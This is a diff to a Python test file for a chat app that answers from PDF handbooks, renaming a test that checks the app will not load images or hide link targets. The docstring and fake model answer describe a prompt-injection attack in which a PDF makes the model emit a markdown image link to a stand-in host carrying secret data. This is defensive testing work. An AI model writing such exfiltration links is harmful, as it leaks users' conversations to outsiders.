@@ -42,7 +42,7 @@ def test_an_answer_without_a_page_says_so(model, handbook):
     assert app.chat_message[1].caption[0].value.startswith("The answer names no page.")
 
 
-def test_an_answer_cannot_load_a_picture_or_hide_a_link(model, handbook):
+def test_an_answer_cannot_load_a_picture_or_hide_the_target_of_a_link(model, handbook):
     """A PDF could tell the model to write a picture link that carries the chat to a stranger."""
     model.answers = ["Look ![x](http://evil.example/?d=secret) and [here](http://evil.example)."]
     app = with_pdf(open_app(), handbook)
